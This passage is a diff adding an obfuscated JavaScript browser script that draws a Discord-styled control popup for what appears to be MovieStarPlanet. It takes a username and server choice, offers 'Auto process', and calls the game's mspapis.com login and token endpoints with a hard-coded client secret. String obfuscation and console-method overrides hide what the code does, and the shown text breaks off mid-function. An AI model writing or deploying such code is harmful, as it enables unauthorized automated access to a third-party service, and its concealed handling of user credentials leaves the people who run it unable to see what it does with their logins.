@@ -1,0 +1,1760 @@
+(function (_0x4910d7, _0x48e530) {
+  const _0xd36a87 = _0x4910d7();
+  while (true) {
+    try {
+      const _0x2bf77b = parseInt(_0x485057(966, 175)) / 1 * (parseInt(_0x485057(776, 418)) / 2) + parseInt(_0x485057(852, 300)) / 3 + -parseInt(_0x485057(527, -262)) / 4 + -parseInt(_0x485057(517, 338)) / 5 + parseInt(_0x485057(315, 283)) / 6 * (parseInt(_0x485057(970, 29)) / 7) + -parseInt(_0x485057(344, -468)) / 8 * (parseInt(_0x485057(675, 189)) / 9) + parseInt(_0x485057(921, 613)) / 10;
+      if (_0x2bf77b === _0x48e530) {
+        break;
+      } else {
+        _0xd36a87.push(_0xd36a87.shift());
+      }
+    } catch (_0x1c3149) {
+      _0xd36a87.push(_0xd36a87.shift());
+    }
+  }
+})(_0x19f620, 666980);
+(function () {
+  const _0x3aed5a = function () {
+    let _0x1dc5a8 = true;
+    return function (_0x2f01bd, _0xc4ac20) {
+      const _0x6bdcdc = _0x1dc5a8 ? function () {
+        if (_0xc4ac20) {
+          const _0x3dad89 = _0xc4ac20.apply(_0x2f01bd, arguments);
+          _0xc4ac20 = null;
+          return _0x3dad89;
+        }
+      } : function () {};
+      _0x1dc5a8 = false;
+      return _0x6bdcdc;
+    };
+  }();
+  const _0x355432 = {
+    'MQoUQ': _0x2ede66(1143, 694, 432, 751),
+    'GrRzu': function (_0x424965, _0x14771a) {
+      return _0x424965(_0x14771a);
+    },
+    'wepdw': function (_0x26af08, _0x57bcc7) {
+      return _0x26af08 + _0x57bcc7;
+    },
+    'JjmGk': '{}.constru' + _0x2ede66(662, 431, 883, 752) + "rn this\")(" + " )",
+    'bSSEh': function (_0x2d8133, _0x408303) {
+      return _0x2d8133(_0x408303);
+    },
+    'ukrAP': "info",
+    'TTVCt': _0x2ede66(253, 159, 574, 276),
+    'mFCwp': _0x2ede66(844, 330, 882, 497) + 'er',
+    'dqgeV': _0x2ede66(681, 1318, 883, 998),
+    'RgAdf': function (_0x147b88, _0x5507b0) {
+      return _0x147b88 + _0x5507b0;
+    },
+    'RkcmQ': "oCBsj",
+    'wIGPw': _0x2ede66(768, 781, 568, 665),
+    'kpMWa': "white",
+    'Tzwzy': function (_0x10f55d, _0x2ce8da) {
+      return _0x10f55d !== _0x2ce8da;
+    },
+    'fsYwo': _0x2ede66(714, 341, 1083, 742),
+    'HaYQi': "none",
+    'xDqkh': function (_0x5c9c81, _0x153719) {
+      return _0x5c9c81 !== _0x153719;
+    },
+    'aqMlU': "VHyTz",
+    'iFpmd': 'block',
+    'PCUXc': "#00aff4",
+    'zYCua': _0x2ede66(1066, 824, 1007, 669),
+    'nAPko': "select",
+    'GaXfV': _0x2ede66(849, 861, 330, 495),
+    'dvzNA': "Poland",
+    'nBVDb': _0x2ede66(1302, 1049, 1418, 1006),
+    'ukCBr': _0x2ede66(642, 478, 1009, 750),
+    'jfIKQ': "change",
+    'zDzVp': "#5865f2",
+    'EQVKj': "#202225",
+    'AwiIv': function (_0x17b7dd, _0x236851) {
+      return _0x17b7dd === _0x236851;
+    },
+    'zGGRS': function (_0x342a03, _0x10221e) {
+      return _0x342a03 === _0x10221e;
+    },
+    'zZoVs': _0x2ede66(610, 851, 196, 583) + _0x2ede66(168, 36, 290, 371),
+    'aqijV': _0x2ede66(33, 274, 253, 455),
+    'LwQLI': _0x2ede66(423, 377, 591, 811),
+    'tNjek': _0x2ede66(1145, 995, 973, 995),
+    'RIJrV': "sorku",
+    'pJeXH': "eRadA",
+    'kDXtd': "qjfbi",
+    'yCSjn': "div",
+    'jJxkk': _0x2ede66(895, 649, 79, 499),
+    'oImIk': function (_0x2453bb, _0x28052c) {
+      return _0x2453bb === _0x28052c;
+    },
+    'ncgcE': _0x2ede66(890, 1203, 1015, 858),
+    'TZOnT': _0x2ede66(912, 771, 1170, 797),
+    'wcPaJ': "mouseenter",
+    'HdoaD': _0x2ede66(590, 323, 545, 573),
+    'KfcGC': "click",
+    'CkaBT': _0x2ede66(635, 12, 445, 281),
+    'grGQB': "CHBJI",
+    'zaPNl': "rgba(0, 0, 0, 0)",
+    'agYsG': "auto",
+    'BsyLF': function (_0x4e1a42, _0x193e25) {
+      return _0x4e1a42 - _0x193e25;
+    },
+    'NtBSC': function (_0x3539f8, _0x1efd68) {
+      return _0x3539f8 - _0x1efd68;
+    },
+    'aPbwV': _0x2ede66(1388, 845, 818, 982),
+    'ldAuz': "enGoN",
+    'BYrTv': "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" + _0x2ede66(169, 274, 969, 532) + _0x2ede66(916, 1397, 1258, 1021) + " Edge/91.0" + _0x2ede66(811, 224, 847, 562),
+    'ATDDf': function (_0x378990, _0x3b07b0) {
+      return _0x378990 * _0x3b07b0;
+    },
+    'fzsbv': function (_0x2194c7, _0x4ac242) {
+      return _0x2194c7 && _0x4ac242;
+    },
+    'GtCwJ': function (_0x4aa11c, _0x6d6252) {
+      return _0x4aa11c - _0x6d6252;
+    },
+    'CMuMw': "3|1|0|2|8|" + _0x2ede66(759, 1044, 685, 802),
+    'IidEw': _0x2ede66(1172, 1151, 1243, 950),
+    'Vaemk': "https://us-secure.mspapis.com",
+    'FmNaJ': "https://eu-secure.mspapis.com",
+    'wToMn': "unity.client",
+    'ZghMY': "secret",
+    'vBtJX': "gameId:j68d",
+    'kzJFf': function (_0x19bcf5, _0x1d514f) {
+      return _0x19bcf5 - _0x1d514f;
+    },
+    'CSmbV': function (_0x2fe720, _0x5a9185) {
+      return _0x2fe720 - _0x5a9185;
+    },
+    'cvfIU': "ckYiP",
+    'XVVjT': "refresh_to" + _0x2ede66(638, -21, 226, 399),
+    'wtuww': "applicatio" + _0x2ede66(775, 77, 61, 485) + "rm-urlenco" + "ded",
+    'oQrMc': "Basic dW5pdHkuY2xpZW50OnNlY3JldA==",
+    'zpgJo': function (_0x37fdf7, _0x4a3fdb, _0x40bffa) {
+      return _0x37fdf7(_0x4a3fdb, _0x40bffa);
+    },
+    'Gctpk': 'EKXVX',
+    'UfMCk': function (_0x2cb359, _0xe3a405) {
+      return _0x2cb359 + _0xe3a405;
+    },
+    'GuMuL': function (_0xb68c13, _0x5174d2) {
+      return _0xb68c13 === _0x5174d2;
+    },
+    'KVIhY': "https://us" + _0x2ede66(538, 451, 1053, 880) + 'om',
+    'jdzjK': "https://eu" + _0x2ede66(609, 711, 1305, 880) + 'om',
+    'UXGWR': function (_0x2fcbd7, _0x2f5f70) {
+      return _0x2fcbd7 === _0x2f5f70;
+    },
+    'JlLXK': "rKBtS",
+    'cItoR': function (_0x593953, _0xd8a097, _0x46a516) {
+      return _0x593953(_0xd8a097, _0x46a516);
+    },
+    'LaumP': "POST",
+    'fWHlH': function (_0x4025ec, _0x1ed188) {
+      return _0x4025ec(_0x1ed188);
+    },
+    'ZgJtQ': "tmIqn",
+    'tgINt': function (_0x7137fb, _0x535a1d) {
+      return _0x7137fb > _0x535a1d;
+    },
+    'zLFvy': "Pysoe",
+    'mnTdo': function (_0x36eff0, _0x45fb48) {
+      return _0x36eff0 + _0x45fb48;
+    },
+    'ADuaE': 'GLloC',
+    'Speph': _0x2ede66(580, 1323, 1033, 948) + "Id found i" + "n token pa" + "yload.",
+    'iXndB': function (_0x3773f2, _0x3d7669) {
+      return _0x3773f2 === _0x3d7669;
+    },
+    'SmcPN': "jJAkV",
+    'yjOny': function (_0x505fd7, _0x31746b) {
+      return _0x505fd7 === _0x31746b;
+    },
+    'LmidA': function (_0x176f7e) {
+      return _0x176f7e();
+    },
+    'JyhcQ': "Start",
+    'fUPMt': _0x2ede66(406, 1184, 580, 778),
+    'DdTxO': "custom",
+    'wZRKs': _0x2ede66(958, 1114, 1240, 1041),
+    'uLqLr': "Please fill in all fields!",
+    'YarFn': function (_0x1914ff, _0x50cf42) {
+      return _0x1914ff === _0x50cf42;
+    },
+    'FHMTU': function (_0x3130e1, _0x52e056) {
+      return _0x3130e1(_0x52e056);
+    },
+    'PxxZA': "Auto proce" + _0x2ede66(1206, 739, 1031, 818) + '!',
+    'UhTzw': function (_0x3b3411, _0xa38e2) {
+      return _0x3b3411(_0xa38e2);
+    },
+    'iqjxF': function (_0x4886f3, _0xa04c5d) {
+      return _0x4886f3 === _0xa04c5d;
+    },
+    'gpzCL': function (_0x23f6e9, _0xaa7f25) {
+      return _0x23f6e9(_0xaa7f25);
+    },
+    'qFZsN': "RWpzd",
+    'qWbYB': function (_0xd198bd, _0x299816) {
+      return _0xd198bd / _0x299816;
+    },
+    'nahOD': "nWTmT",
+    'TkKmj': function (_0x28ed16, _0x3539d0) {
+      return _0x28ed16 % _0x3539d0;
+    },
+    'szkKg': _0x2ede66(205, 190, 417, 306) + "ol-popup",
+    'IRUDJ': "Popup already exists!",
+    'tbyya': _0x2ede66(1294, 1250, 1167, 895),
+    'qQTfE': "Close",
+    'mavzY': function (_0x343f79, _0x389807, _0x350b00, _0x49720a) {
+      return _0x343f79(_0x389807, _0x350b00, _0x49720a);
+    },
+    'DMVPT': _0x2ede66(670, 1084, 972, 844),
+    'LHFYL': _0x2ede66(876, 225, 631, 623) + "rname",
+    'ZNZWk': _0x2ede66(792, 998, 1166, 977) + _0x2ede66(-204, -38, 39, 172) + "e server",
+    'dgCOe': "input",
+    'jDphY': "vipCheckbox",
+    'wjBIr': "is VIP",
+    'SCYxe': 'touchmove',
+    'qqULA': _0x2ede66(348, 355, 462, 216),
+    'oxZlG': "dblclick"
+  };
+  const _0x58b8c6 = function () {
+    let _0x5a035d = true;
+    return function (_0x3edb54, _0x4b6b0c) {
+      const _0x2cda0d = {
+        nmRIP: function (_0x54abc4, _0x3c4407) {
+          return _0x54abc4 !== _0x3c4407;
+        },
+        fLhhl: _0x355432.MQoUQ,
+        XmROa: function (_0x5bc02a, _0x2e3f59) {
+          return _0x5bc02a === _0x2e3f59;
+        },
+        qMvCO: "jgsSz"
+      };
+      const _0x368a4b = _0x5a035d ? function () {
+        if (_0x2cda0d.fLhhl !== 'rwBYv') {
+          _0x444f51.log("Error during login: " + _0x15001b);
+        } else {
+          if (_0x4b6b0c) {
+            const _0x5119f8 = _0x4b6b0c.apply(_0x3edb54, arguments);
+            _0x4b6b0c = null;
+            return _0x5119f8;
+          }
+        }
+      } : function () {};
+      _0x5a035d = false;
+      return _0x368a4b;
+    };
+  }();
+  const _0x6d260 = _0x58b8c6(this, function () {
+    const _0x5ec4f8 = function () {
+      let _0x1efc6f;
+      try {
+        _0x1efc6f = Function("return (function() " + _0x355432.JjmGk + ');')();
+      } catch (_0x587678) {
+        _0x1efc6f = window;
+      }
+      return _0x1efc6f;
+    };
+    const _0x130b9a = _0x5ec4f8();
+    const _0x5b788e = _0x130b9a[_0x2ede66(1355, 1793, 1108, 871)] = _0x130b9a.console || {};
+    const _0x2bfb06 = [_0x2ede66(471, 853, 438, 201), _0x2ede66(1303, 1453, 772, 535), _0x355432[_0x2ede66(811, 593, 564, 327)], _0x2ede66(1310, 1071, 955, 718), _0x2ede66(-262, -930, -972, 408), _0x2ede66(1168, 956, 817, 580), _0x2ede66(1245, 1191, 805, 568)];
+    for (let _0x3f719e = 0; _0x3f719e < _0x2bfb06[_0x2ede66(-139, -614, -689, 691)]; _0x3f719e++) {
+      if (_0x355432.TTVCt === _0x355432[_0x2ede66(-515, -671, -538, 842)]) {
+        const _0xe7f03c = _0x58b8c6.constructor.prototype[_0x2ede66(1328, 865, 465, 228)](_0x58b8c6);
+        const _0x219ef3 = _0x2bfb06[_0x3f719e];
+        const _0x268b3c = _0x5b788e[_0x219ef3] || _0xe7f03c;
+        _0xe7f03c[_0x2ede66(1357, 1162, 646, 409)] = _0x58b8c6[_0x2ede66(-672, -1217, -1152, 228)](_0x58b8c6);
+        _0xe7f03c[_0x2ede66(-68, -614, -668, 712)] = _0x268b3c[_0x2ede66(1252, 1417, 949, 712)].bind(_0x268b3c);
+        _0x5b788e[_0x219ef3] = _0xe7f03c;
+      } else {
+        _0x355432[_0x2ede66(-34, -561, -739, 641)](_0x3fdb17, _0x2ede66(-767, -1005, -976, 404) + _0x2ede66(955, 1157, 660, 423) + _0x2ede66(-306, -1493, -1207, 173) + _0x2ede66(-638, -1131, -1149, 231));
+        return;
+      }
+    }
+  });
+  _0x6d260();
+  let _0x4fcefa = false;
+  function _0x2ede66(_0x254a88, _0x5c9cbc, _0x406f85, _0x25ff8b) {
+    const _0x442460 = _0x3aed5a(this, function () {
+      const _0x5e1c4e = function () {
+        let _0x47ab9b;
+        try {
+          _0x47ab9b = Function("return (function() {}.constructor(\"return this\")( ));")();
+        } catch (_0x38b370) {
+          _0x47ab9b = window;
+        }
+        return _0x47ab9b;
+      };
+      const _0x588390 = _0x5e1c4e();
+      const _0x115c6e = _0x588390.console = _0x588390.console || {};
+      const _0x3da465 = ["log", "warn", "info", "error", "exception", "table", "trace"];
+      for (let _0x37f948 = 0; _0x37f948 < _0x3da465.length; _0x37f948++) {
+        const _0x1e8ec7 = _0x3aed5a.constructor.prototype.bind(_0x3aed5a);
+        const _0x72c022 = _0x3da465[_0x37f948];
+        const _0xa99436 = _0x115c6e[_0x72c022] || _0x1e8ec7;
+        _0x1e8ec7.__proto__ = _0x3aed5a.bind(_0x3aed5a);
+        _0x1e8ec7.toString = _0xa99436.toString.bind(_0xa99436);
+        _0x115c6e[_0x72c022] = _0x1e8ec7;
+      }
+    });
+    _0x442460();
+    return _0x485057(_0x25ff8b + 69, _0x254a88);
+  }
+  let _0x391f4c = null;
+  let _0x2b6ce8 = null;
+  let _0x455280 = 0;
+  function _0x4965b3(_0x19ced5) {
+    const _0x573ee0 = document["getElement" + _0x2ede66(1318, 1332, 1162, 615)](_0x355432.mFCwp);
+    const _0x33f479 = document.createElement('div');
+    _0x33f479.textContent = '[' + new Date()[_0x2ede66(1307, 958, 1151, 566) + "meString"]() + "] " + _0x19ced5;
+    _0x33f479.style[_0x2ede66(1273, 871, 1117, 427)] = _0x2ede66(1708, 1516, 1552, 884) + _0x2ede66(1116, 589, 960, 616) + _0x2ede66(1570, 1341, 1414, 741) + "x;\n       " + "     word-" + "break: bre" + "ak-all;\n  " + _0x2ede66(1402, 1532, 1246, 954);
+    _0x573ee0.appendChild(_0x33f479);
+    _0x573ee0.scrollTop = _0x573ee0[_0x2ede66(1693, 1319, 1537, 815) + 'ht'];
+  }
+  if (document.getElementById(_0x355432[_0x2ede66(561, 369, 46, 236)])) {
+    console.log("Popup already exists!");
+    return;
+  }
+  const _0x3f5049 = document[_0x2ede66(358, 798, 947, 595) + _0x2ede66(338, 277, 187, 437)]("div");
+  _0x3f5049.id = _0x2ede66(-127, 440, 455, 306) + "ol-popup";
+  _0x3f5049.style.cssText = "\n        position: fixed;\n        top: 0;\n        " + _0x2ede66(-122, 259, 204, 222) + "       wid" + "th: 100%;\n" + _0x2ede66(1389, 987, 1140, 1033) + "ight: 100%" + _0x2ede66(110, 580, 559, 303) + _0x2ede66(409, 820, 513, 673) + ": rgba(0, " + "0, 0, 0.5)" + _0x2ede66(-12, 57, 101, 303) + "display: f" + _0x2ede66(1053, 653, 815, 631) + "   justify" + _0x2ede66(1004, 330, 1016, 727) + "center;\n  " + _0x2ede66(820, 1318, 984, 992) + "n-items: c" + "enter;\n   " + "     z-ind" + _0x2ede66(-251, 209, -203, 175) + "\n        f" + _0x2ede66(876, 438, 763, 663) + ": 'Whitney" + _0x2ede66(1361, 887, 1207, 935) + "ica Neue'," + " Helvetica" + _0x2ede66(1127, 657, 801, 943) + _0x2ede66(191, 299, 691, 472) + "\n        p" + "ointer-eve" + "nts: none;" + " /* ADD TH" + _0x2ede66(-1, 121, 300, 321) + "\n    ";
+  const _0x2902f9 = document["createElem" + _0x2ede66(-7, 317, 374, 437)](_0x2ede66(77, 404, 826, 424));
+  _0x2902f9[_0x2ede66(610, 464, 1205, 803)][_0x2ede66(520, -16, 193, 427)] = "\n        b" + _0x2ede66(584, 567, 163, 480) + " #36393f;\n" + _0x2ede66(1063, 1353, 849, 972) + "rder-radiu" + _0x2ede66(554, 1361, 1018, 959) + "      padd" + "ing: 16px;" + "\n        w" + _0x2ede66(693, 1373, 1055, 949) + _0x2ede66(1259, 1027, 837, 887) + _0x2ede66(150, -42, 659, 310) + "ite;\n     " + "   box-sha" + _0x2ede66(539, 1099, 419, 706) + "x 24px rgb" + "a(0, 0, 0," + " 0.3);\n   " + "     curso" + _0x2ede66(465, -123, -1, 191) + "       use" + "r-select: " + _0x2ede66(621, 723, 754, 714) + _0x2ede66(723, -102, 623, 274) + _0x2ede66(625, 890, 518, 529) + "0.3s ease;" + "\n        p" + "ointer-eve" + _0x2ede66(863, 1364, 1390, 965) + _0x2ede66(577, 561, 61, 215) + _0x2ede66(700, 52, 170, 321) + _0x2ede66(560, -98, -13, 296);
+  const _0x9870e2 = document.createElement("div");
+  _0x9870e2.style.cssText = _0x2ede66(817, 212, 707, 433) + _0x2ede66(1214, 654, 821, 925) + _0x2ede66(608, 665, 766, 688) + _0x2ede66(1100, 463, 922, 857) + "content: s" + "pace-betwe" + _0x2ede66(358, 241, 10, 223) + "  align-it" + "ems: cente" + _0x2ede66(300, 44, 466, 200) + _0x2ede66(840, 571, 1303, 938) + _0x2ede66(1013, 1003, 927, 588) + ";\n        " + _0x2ede66(-116, -7, 200, 235) + _0x2ede66(736, 1240, 691, 939) + ";\n        " + "border-bot" + _0x2ede66(473, 329, 912, 652) + "olid #4f54" + "5c;\n      " + "  cursor: " + "move;\n    ";
+  const _0x1482a7 = document["createElem" + _0x2ede66(885, 462, 365, 437)]("div");
+  _0x1482a7[_0x2ede66(1162, 467, 1076, 803)].cssText = "\n        d" + _0x2ede66(537, 485, 543, 925) + "ex;\n      " + "  align-it" + "ems: cente" + "r;\n       " + " gap: 8px;" + "\n    ";
+  const _0x47d885 = document.createElement('h3');
+  _0x47d885[_0x2ede66(751, 1146, 354, 737) + 't'] = _0x2ede66(488, 553, 672, 907);
+  _0x47d885.style.cssText = "\n        margin: 0;\n        font-size: 16px;\n        font-weight: 600;\n        color: white;\n    ";
+  const _0x22a1fd = document[_0x2ede66(847, 494, 612, 595) + "ent"]("div");
+  _0x22a1fd.innerHTML = "\n        <svg width=\"20\" height=\"20\" vie" + _0x2ede66(699, 477, 62, 494) + "24 24\" fil" + _0x2ede66(960, 521, 380, 744) + _0x2ede66(638, 6, 147, 453) + "          " + _0x2ede66(632, 949, 1027, 808) + "19.27 5.33" + "C17.94 4.7" + "1 16.5 4.2" + "6 15 4a.09" + ".09 0 0 0-" + _0x2ede66(436, 747, 941, 651) + _0x2ede66(633, 845, 703, 849) + "6-.53 1.09" + _0x2ede66(78, 402, 41, 277) + _0x2ede66(448, 419, 370, 442) + _0x2ede66(344, 965, 895, 519) + ".34-.35-.7" + "6-.54-1.09" + "c-.01-.02-" + ".04-.03-.0" + "7-.03c-1.5" + _0x2ede66(1081, 996, 655, 1063) + _0x2ede66(190, 875, 699, 543) + _0x2ede66(1288, 962, 1033, 927) + "02.01-.03." + _0x2ede66(854, 419, 522, 654) + ".07-3.47 8" + ".03-3.1 11" + _0x2ede66(499, 618, 507, 947) + "01.04.03.0" + "5c1.8 1.32" + " 3.53 2.12" + " 5.24 2.65" + "c.03.01.06" + " 0 .07-.02" + _0x2ede66(765, 742, 733, 326) + "-1.13 1.07" + "-1.74c.02-" + ".04 0-.08-" + _0x2ede66(-168, -175, -198, 187) + _0x2ede66(1001, 1007, 1252, 810) + '1-.48-1.64' + _0x2ede66(904, 275, 874, 702) + ".02-.04-.0" + "8-.01-.11c" + ".11-.08.22" + "-.17.33-.2" + _0x2ede66(804, 773, 920, 767) + _0x2ede66(1349, 1381, 1081, 988) + _0x2ede66(-209, 624, 144, 230) + _0x2ede66(644, 316, -101, 270) + _0x2ede66(289, -135, 585, 203) + "0c.02-.01." + "05-.01.07." + _0x2ede66(97, 385, -79, 179) + _0x2ede66(1156, 1170, 1316, 976) + "5c.04.03.0" + _0x2ede66(160, 63, 96, 488) + "1c-.52.31-" + "1.07.56-1." + _0x2ede66(423, 746, 287, 642) + ".01-.05.06" + _0x2ede66(281, 729, 703, 315) + _0x2ede66(1292, 1350, 1055, 997) + "19 1.07 1." + "74c.03.01." + "06.02.09.0" + '1c1.72-.53' + _0x2ede66(132, 701, 490, 547) + " 5.25-2.65" + "c.02-.01.0" + _0x2ede66(429, 678, 152, 516) + "05c.44-4.5" + "3-.73-8.46" + "-3.1-11.95" + "c-.01-.01-" + _0x2ede66(670, 51, 766, 390) + "4-.02zM8.5" + _0x2ede66(278, 59, 19, 341) + ".03 0-1.89" + "-.95-1.89-" + "2.12s.84-2" + ".12 1.89-2" + ".12c1.06 0" + " 1.9.96 1." + "89 2.12c0 " + _0x2ede66(802, 1403, 1101, 1060) + ".12-1.89 2" + ".12zm6.97 " + "0c-1.03 0-" + "1.89-.95-1" + ".89-2.12s." + _0x2ede66(926, 1443, 1316, 1018) + _0x2ede66(547, 206, 403, 475) + "06 0 1.9.9" + "6 1.89 2.12c0 1.17-.83 2.12-1.89 2.12z\"/>\n        </svg>\n    ";
+  _0x22a1fd[_0x2ede66(1116, 1131, 622, 803)][_0x2ede66(488, 498, 379, 427)] = "\n        color: #616" + _0x2ede66(1268, 1258, 416, 850) + "     curso" + "r: pointer" + _0x2ede66(567, 601, 210, 303) + _0x2ede66(614, 134, 519, 181) + ": color 0." + "2s;\n      " + "  display:" + " flex;\n   " + _0x2ede66(1308, 1141, 663, 1043) + "-items: ce" + "nter;\n    ";
+  _0x22a1fd.addEventListener("mouseenter", function () {
+    _0x22a1fd.style.color = _0x355432.dqgeV;
+  });
+  _0x22a1fd.addEventListener(_0x355432.HdoaD, function () {
+    _0x22a1fd[_0x2ede66(196, 337, 79, 803)].color = "#828790ff";
+  });
+  _0x22a1fd.addEventListener(_0x355432[_0x2ede66(968, 376, 391, 582)], function (_0x545149) {
+    _0x545149.stopPropagation();
+    window.open("https://discord.gg/DTaQr8xFUe", "_blank");
+  });
+  _0x1482a7.appendChild(_0x47d885);
+  _0x1482a7[_0x2ede66(1087, 827, 259, 689) + 'd'](_0x22a1fd);
+  const _0x30dad3 = document.createElement("div");
+  _0x30dad3.style.cssText = _0x2ede66(260, 789, 653, 433) + _0x2ede66(1083, 1128, 953, 925) + _0x2ede66(350, 886, 280, 688) + "  gap: 8px" + ";\n        " + "align-item" + _0x2ede66(1291, 1221, 1302, 1001) + "\n    ";
+  const _0x2487de = document[_0x2ede66(469, 481, 733, 595) + "ent"](_0x355432[_0x2ede66(957, 601, 977, 980)]);
+  _0x2487de.innerHTML = '−';
+  _0x2487de.title = "Minimize";
+  _0x2487de.style[_0x2ede66(361, -18, 128, 427)] = "\n        b" + _0x2ede66(915, 253, 548, 480) + _0x2ede66(1229, 1110, 1198, 872) + "     borde" + _0x2ede66(310, 833, 1042, 720) + "       col" + _0x2ede66(953, 974, 1353, 1054) + "e;\n       " + " font-size" + ": 18px;\n  " + "      curs" + _0x2ede66(1103, 962, 592, 853) + "r;\n       " + " padding: " + _0x2ede66(832, 1069, 665, 780) + " width: 20" + "px;\n      " + _0x2ede66(375, 242, 365, 345) + "20px;\n    " + "    border" + "-radius: 3" + _0x2ede66(548, -125, 6, 250) + _0x2ede66(579, 186, 857, 463) + " flex;\n   " + "     align" + "-items: ce" + "nter;\n    " + _0x2ede66(95, 448, 338, 398) + "y-content:" + " center;\n " + "       lin" + _0x2ede66(687, 940, 519, 837) + "1;\n    ";
+  _0x2487de[_0x2ede66(739, 705, 452, 845) + "stener"](_0x355432[_0x2ede66(631, 442, 422, 397)], function () {
+    if (_0x355432[_0x2ede66(459, 495, 1047, 577)] !== "YPfyu") {
+      _0x2487de[_0x2ede66(1302, 721, 1184, 803)][_0x2ede66(611, 591, 1251, 673)] = "#4f545c";
+    } else {
+      throw new _0x57d12a(_0x2ede66(466, 528, 502, 610) + _0x296028.status);
+    }
+  });
+  _0x2487de.addEventListener(_0x2ede66(871, 954, 953, 573), function () {
+    _0x2487de[_0x2ede66(996, 746, 774, 803)][_0x2ede66(749, 499, 169, 673)] = _0x2ede66(657, 407, 209, 474);
+  });
+  const _0x3ef0ad = document.createElement(_0x2ede66(1287, 477, 707, 895));
+  _0x3ef0ad.innerHTML = '×';
+  _0x3ef0ad.title = _0x355432[_0x2ede66(905, 352, 630, 460)];
+  _0x3ef0ad.style.cssText = "\n        b" + _0x2ede66(840, 201, 534, 480) + " none;\n   " + _0x2ede66(664, 536, 493, 392) + _0x2ede66(1076, 311, 883, 720) + "       col" + "or: #b9bbb" + "e;\n       " + " font-size" + ": 18px;\n  " + _0x2ede66(558, 1200, 1006, 966) + "or: pointe" + _0x2ede66(629, 59, 626, 200) + " padding: " + "0;\n       " + " width: 20" + "px;\n      " + _0x2ede66(334, 204, 60, 345) + "20px;\n    " + "    border" + "-radius: 3" + _0x2ede66(541, 216, 429, 250) + _0x2ede66(247, 453, 283, 463) + _0x2ede66(1253, 1133, 853, 1023) + "     align" + "-items: ce" + "nter;\n    " + "    justif" + "y-content:" + _0x2ede66(502, 146, 844, 479) + _0x2ede66(386, -120, 286, 312) + _0x2ede66(784, 401, 1254, 837) + _0x2ede66(916, 977, 1012, 882);
+  _0x3ef0ad[_0x2ede66(662, 1270, 902, 845) + "stener"]("mouseenter", function () {
+    _0x3ef0ad.style.background = _0x355432.wIGPw;
+    _0x3ef0ad.style.color = "white";
+  });
+  _0x3ef0ad[_0x2ede66(962, 870, 935, 845) + "stener"]("mouseleave", function () {
+    if (_0x355432.fsYwo !== _0x355432.fsYwo) {
+      _0x365c0c.style.background = "#5865f2";
+    } else {
+      _0x3ef0ad.style.background = "none";
+      _0x3ef0ad.style.color = "#b9bbbe";
+    }
+  });
+  _0x30dad3.appendChild(_0x2487de);
+  _0x30dad3.appendChild(_0x3ef0ad);
+  _0x9870e2.appendChild(_0x1482a7);
+  _0x9870e2.appendChild(_0x30dad3);
+  const _0xa3eb9c = document.createElement(_0x2ede66(471, 576, 669, 424));
+  _0xa3eb9c.style.cssText = "\n        t" + _0x2ede66(738, 1314, 1085, 1005) + _0x2ede66(425, 800, 696, 686) + _0x2ede66(992, 1069, 619, 912) + "    overfl" + _0x2ede66(824, 677, 633, 1039) + ";\n    ";
+  const _0x14e3d8 = document["createElem" + _0x2ede66(407, 626, 741, 437)](_0x2ede66(226, 156, 853, 424));
+  _0x14e3d8.style[_0x2ede66(255, 378, 48, 427)] = "\n        d" + _0x2ede66(1321, 712, 1196, 925) + _0x2ede66(892, 1075, 710, 688) + _0x2ede66(89, 155, 617, 403) + _0x2ede66(620, 272, 264, 278) + _0x2ede66(470, 456, 567, 260) + "    gap: 1" + "2px;\n    ";
+  function _0x19a88a() {
+    const _0x35e91e = document.createElement("div");
+    const _0x1e3fa0 = document.createElement('label');
+    _0x1e3fa0.textContent = _0x355432.zYCua;
+    _0x1e3fa0.style.cssText = "\n            display: block;\n            margin-bottom: 6px;\n            font-size: 12px;\n            font-weight: 600;\n            color: #b9bbbe;\n            text-transform: uppercase;\n            letter-spacing: 0.5px;\n        ";
+    const _0xfd9de2 = document.createElement("select");
+    _0xfd9de2.style.cssText = "\n            width: 100%;\n            padding: 8px;\n            background: #40444b;\n            border: 1px solid #202225;\n            border-radius: 3px;\n            color: white;\n            font-size: 14px;\n            box-sizing: border-box;\n            outline: none;\n            transition: border-color 0.2s;\n            cursor: pointer;\n        ";
+    const _0x1eecfb = {
+      value: '',
+      text: "Select a server",
+      disabled: true
+    };
+    const _0x4f2078 = {
+      value: 'US',
+      text: "United States"
+    };
+    const _0x335ddd = {
+      value: 'GB',
+      text: "United Kingdom"
+    };
+    const _0x276118 = {
+      value: 'NL',
+      text: "Netherlands"
+    };
+    const _0x4540a9 = {
+      value: 'IE',
+      text: _0x355432.GaXfV
+    };
+    const _0x3d4409 = {
+      value: 'DK',
+      text: "Denmark"
+    };
+    const _0x74756e = {
+      value: 'FR',
+      text: "France"
+    };
+    const _0x1e4ca7 = {
+      value: 'PL',
+      text: "Poland"
+    };
+    const _0x2abaf5 = {
+      value: 'SE',
+      text: "Sweden"
+    };
+    const _0x23eb9a = {
+      value: 'NO',
+      text: "Norway"
+    };
+    const _0x59846d = {
+      value: 'FI',
+      text: _0x355432.nBVDb
+    };
+    const _0x8d5cf8 = {
+      value: 'TR',
+      text: _0x355432.ukCBr
+    };
+    const _0x3018c8 = {
+      value: 'ES'
+    };
+    _0x3018c8.text = "Spain";
+    const _0x5a3d31 = {
+      value: 'DE',
+      text: "Germany"
+    };
+    const _0x23471c = [_0x1eecfb, _0x4f2078, _0x335ddd, _0x276118, _0x4540a9, _0x3d4409, _0x74756e, _0x1e4ca7, _0x2abaf5, _0x23eb9a, _0x59846d, _0x8d5cf8, _0x3018c8, _0x5a3d31];
+    _0x23471c.forEach(_0x4dd5fa => {
+      const _0x3c4dfc = document.createElement("option");
+      _0x3c4dfc.value = _0x4dd5fa.value;
+      _0x3c4dfc.textContent = _0x4dd5fa.text;
+      if (_0x4dd5fa.disabled) {
+        _0x3c4dfc.disabled = true;
+        _0x3c4dfc.selected = true;
+      }
+      _0xfd9de2.appendChild(_0x3c4dfc);
+    });
+    const _0x326f13 = document.createElement("input");
+    _0x326f13.type = "text";
+    _0x326f13.placeholder = "Enter custom server URL";
+    _0x326f13.style.cssText = "\n            width: 100%;\n            padding: 8px;\n            background: #40444b;\n            border: 1px solid #202225;\n            border-radius: 3px;\n            color: white;\n            font-size: 14px;\n            box-sizing: border-box;\n            outline: none;\n            transition: border-color 0.2s;\n            margin-top: 8px;\n            display: none;\n        ";
+    _0x326f13.addEventListener("focus", function () {
+      _0x326f13.style.borderColor = "#00aff4";
+    });
+    _0x326f13.addEventListener("blur", function () {
